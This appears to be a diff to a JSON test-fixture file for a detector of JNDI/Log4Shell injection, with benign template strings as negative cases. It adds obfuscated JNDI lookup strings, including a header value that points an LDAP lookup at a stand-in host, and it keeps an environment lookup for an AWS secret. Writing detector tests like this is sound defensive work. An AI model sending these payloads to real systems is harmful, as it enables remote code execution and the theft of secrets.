@@ -30,6 +30,20 @@
     "q",
     "${env:AWS_SECRET}\\xe9"
    ]
+  ],
+  "jndi.nested": [
+   [
+    "q",
+    "${${lower:j}ndi:x}"
+   ],
+   [
+    "q",
+    "${${env:NaN:-j}ndi${env:NaN:-:}}"
+   ],
+   [
+    "q",
+    "${${::-j}${::-n}di:x}"
+   ]
   ]
  },
  "detect": [
@@ -37,7 +51,21 @@
    "q",
    "${jndi:ldap://x.test/a}",
    "jndi"
+  ],
+  [
+   "x-api-version",
+   "${${::-j}${::-n}${::-d}${::-i}:${::-l}dap://x.test/a}",
+   "jndi"
   ]
  ],
- "benign": []
+ "benign": [
+  [
+   "q",
+   "${total} items"
+  ],
+  [
+   "tpl",
+   "Hello ${name}"
+  ]
+ ]
 }
